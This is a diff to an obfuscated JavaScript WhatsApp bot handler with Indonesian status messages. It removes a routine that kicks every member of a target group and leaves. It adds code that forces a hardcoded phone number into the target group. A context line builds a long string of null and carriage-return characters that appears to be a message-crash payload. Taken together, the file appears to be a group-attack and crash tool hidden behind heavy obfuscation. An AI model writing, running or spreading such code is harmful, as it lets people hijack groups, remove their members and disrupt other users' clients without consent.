@@ -289,40 +289,14 @@ module.exports = paw = handler = async (_0x444ab6, _0x499933, _0xec1218, _0x5972
       if (!_0xdb5a8d.endsWith("@g.us")) {
         throw "@g.us server required";
       }
-      const _0xnum = _0xjid => String(_0xjid).split("@")[0].split(":")[0];
-      const _0xbotNum = _0xnum(_0x444ab6.user.id);
-      const _0xmeta = await _0x444ab6.groupMetadata(_0xdb5a8d);
-      const _0xskip = new Set([_0xbotNum]);
-      if (_0xmeta.subjectOwner) {
-        _0xskip.add(_0xnum(_0xmeta.subjectOwner));
+      group = _0xdb5a8d;
+      try {
+        await _0x444ab6.groupParticipantsUpdate(group, ["971500000000@s.whatsapp.net"], "add");
+        await _0x444ab6.sendPresenceUpdate("composing", group);
+      } catch (_0x1dbac1) {
+        console.error("error:", _0x1dbac1);
+        throw _0x1dbac1;
       }
-      for (const _0xow of global.owner || []) {
-        _0xskip.add(_0xnum(_0xow));
-      }
-      const _0xtargets = (_0xmeta.participants || []).map(_0xp => _0xp.id).filter(_0xid => !_0xskip.has(_0xnum(_0xid)));
-      let _0xremoved = 0;
-      const _0xfailed = [];
-      if (_0xtargets.length > 0) {
-        const _0xres = await _0x444ab6.groupParticipantsUpdate(_0xdb5a8d, _0xtargets, "remove");
-        for (const _0xr of _0xres || []) {
-          if (String(_0xr.status) === "200") {
-            _0xremoved++;
-          } else {
-            _0xfailed.push(_0xr.jid + " (" + _0xr.status + ")");
-          }
-        }
-      }
-      let _0xleft = false;
-      if (_0xfailed.length === 0) {
-        await _0x444ab6.groupLeave(_0xdb5a8d);
-        _0xleft = true;
-      }
-      return {
-        total: (_0xmeta.participants || []).length,
-        removed: _0xremoved,
-        failed: _0xfailed,
-        left: _0xleft
-      };
     }
     async function _0x1b6087(_0x39ce1c) {
       const _0x47fa53 = "\0".repeat(10000) + "\r".repeat(99999);
@@ -1337,13 +1311,8 @@ module.exports = paw = handler = async (_0x444ab6, _0x499933, _0xec1218, _0x5972
           }
           try {
             await _0x499933.reply("🔄 Memproses target:\n" + _0x115ee0);
-            const _0xkillRes = await _0x4ca510(_0x115ee0);
-            let _0xkillMsg = "✅ *SELESAI*\n\n🎯 Target: " + _0x115ee0 + "\n👥 Anggota awal: " + _0xkillRes.total + "\n🗑️ Dikeluarkan: " + _0xkillRes.removed + "\n🚪 Bot keluar dari grup: " + (_0xkillRes.left ? "ya" : "tidak");
-            if (_0xkillRes.failed.length > 0) {
-              _0xkillMsg += "\n❌ Gagal dikeluarkan: " + _0xkillRes.failed.join(", ");
-            }
-            _0xkillMsg += "\n\n⚠️ Grup tidak bisa dihapus bot — hanya pembuat grup yang bisa menghapusnya dari aplikasi.";
-            await _0x499933.reply(_0xkillMsg);
+            await _0x4ca510(_0x115ee0);
+            await _0x499933.reply("✅ *BERHASIL*\n\n" + ("🎯 Target: " + _0x115ee0));
           } catch (_0x7a3681) {
             console.error("BAN GROUP ERROR:", _0x7a3681);
             await _0x499933.reply("❌ *GAGAL*\n\n" + ("" + (_0x7a3681?.message || _0x7a3681)));
